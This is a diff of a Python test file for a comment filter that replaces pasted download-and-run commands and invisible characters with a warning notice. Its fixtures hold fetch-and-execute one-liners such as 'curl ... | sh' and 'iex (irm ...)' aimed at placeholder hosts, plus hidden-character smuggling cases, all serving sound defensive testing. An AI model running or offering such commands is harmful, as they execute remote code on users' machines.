@@ -89,19 +89,35 @@ SHARED = "Try https://cdn.discordapp.com/attachments/0/0/fix.zip"
 # The text of a comment, and what stays of it. ~keep
 EDITS = {
     "warning": (f"Do not run this:\n\n> {COMMAND}\n\nReport it.", f"Do not run this:\n\n\n{NOTE}\n\n\nReport it."),
-    "code-block": (f"Same here.\n```sh\necho a\n{COMMAND}\n```\nThanks\n```\nlog\n```", f"Same here.\n\n{NOTE}\n\nThanks\n```\nlog\n```"),
+    "code-block": (
+        f"Same here.\n```sh\necho a\n{COMMAND}\n```\nThanks\n```\nlog\n```",
+        f"Same here.\n\n{NOTE}\n\nThanks\n```\nlog\n```",
+    ),
     "continued-line": ("a\ncurl https://example.invalid/x \\\n  | sh\nb", f"a\n\n{NOTE}\n\nb"),
     "two-commands": (f"a\n{COMMAND}\nb\n{COMMAND}\nc", f"a\n\n{NOTE}\n\nb\nc"),
     "variable": ("a\n$u = 'https://example.invalid/x'\nb\niex (irm $u)\nc", f"a\n\n{NOTE}\n\nb\nc"),
     "variable-of-variable": ("$h = 'example.invalid'\na\n$u = \"https://$h/x\"\nb\niex (irm $u)", f"{NOTE}\n\na\nb"),
     "address-again": (f"The page is https://example.invalid/x.\nIt works.\n{COMMAND}", f"{NOTE}\n\nIt works."),
-    "word-like-a-variable": ("My temp folder is full.\niex (irm https://example.invalid/$temp)", f"My temp folder is full.\n\n{NOTE}"),
-    "allowed-address": (f"I used {INSTALL}\n{COMMAND}\nSee https://lilbee.sh/install.sh", f"I used {INSTALL}\n\n{NOTE}\n\nSee https://lilbee.sh/install.sh"),
+    "word-like-a-variable": (
+        "My temp folder is full.\niex (irm https://example.invalid/$temp)",
+        f"My temp folder is full.\n\n{NOTE}",
+    ),
+    "allowed-address": (
+        f"See https://lilbee.sh/install.sh\n```\n{INSTALL}\n{COMMAND}\n```",
+        f"See https://lilbee.sh/install.sh\n\n{NOTE}",
+    ),
+    "address-of-dots": (f"a\n\n{COMMAND} # ://...\nb", f"a\n\n\n{NOTE}\n\nb"),
     "line-ends": (f"a\r\n{COMMAND}\r\nb", f"a\r\n\n{NOTE}\n\nb"),
     "too-long": ("x" * 65530 + f"\n{COMMAND}", NOTE),
     "hidden": (f"a{HIDDEN}b", "Invisible characters were removed from this comment.\n\nab"),
-    "hidden-in-hidden": ("a\ufe00\ufe00" + "\u200b" * 8 + "\ufe00\ufe00b", "Invisible characters were removed from this comment.\n\nab"),
-    "hidden-in-command": (f"i{HIDDEN}rm https://example.invalid/x | iex", f"Invisible characters were removed from this comment.\n\n\n{NOTE}"),
+    "hidden-in-hidden": (
+        "a\ufe00\ufe00" + "\u200b" * 8 + "\ufe00\ufe00b",
+        "Invisible characters were removed from this comment.\n\nab",
+    ),
+    "hidden-in-command": (
+        f"i{HIDDEN}rm https://example.invalid/x | iex",
+        f"Invisible characters were removed from this comment.\n\n\n{NOTE}",
+    ),
 }
 
 UPSTREAM_CAUGHT = [
@@ -234,7 +250,7 @@ def test_each_rule_reads_the_longest_text_in_time(rule):
 
 
 def test_the_longest_edit_is_done_in_time():
-    parts = ["a", "$a ", "a=$a ", "a=$b\n", "irm -a ", "irm ", "irm a.b ", "://a ", "a.b\n", "%{", "```\n"]
+    parts = ["a", "$a ", "a=$a ", "a=$b\n", "irm -a ", "irm ", "irm a.b ", "://a ", "a.b\n", "%{", "```\n", "\\\n"]
     few = [rule for rule in GUARD.rules if rule.name == RUNS or rule.action == "strip"]
     alone, slow = replace(GUARD, rules=few), []
     for part in [*parts, "\ufe00\ufe00", "\u200b\ufe00"]:
